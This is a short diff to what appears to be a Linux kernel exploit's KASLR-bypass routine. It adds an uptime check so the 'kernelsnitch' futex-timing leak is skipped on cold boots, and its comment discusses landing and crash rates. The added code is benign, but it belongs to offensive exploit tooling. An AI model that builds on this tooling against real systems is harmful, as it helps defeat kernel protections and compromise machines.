@@ -675,6 +675,32 @@ uint64_t slide_child_leak_stext(void) {
 }
 
 int slide_leak_kernel_base(void) {
+  {
+    /* kernelsnitch's futex-hash timing needs warm per-cpu caches; on a
+     * fresh boot the leak misses and every attempt lands nowhere
+     * (observed: ~35 attempts on cold boots = zero landings, while warm
+     * boots crash on the first landed attempt). Fail fast instead. */
+    const char *uv = getenv("SLIDE_UPTIME_MIN");
+    if (uv && *uv) {
+      double minup = atof(uv);
+      double up = 0;
+      int fd = open("/proc/uptime", O_RDONLY);
+      if (fd >= 0) {
+        char b[64];
+        ssize_t n = read(fd, b, sizeof(b) - 1);
+        close(fd);
+        if (n > 0) {
+          b[n] = 0;
+          up = atof(b);
+        }
+      }
+      if (up < minup) {
+        pr_warning("slide uptime %.0fs < SLIDE_UPTIME_MIN %.0fs — "
+                   "cold-boot kernelsnitch misses; skip\n", up, minup);
+        return 0;
+      }
+    }
+  }
   int max_attempts = SLIDE_MAX_ATTEMPTS;
   {
     const char *v = getenv("SLIDE_ATTEMPTS");
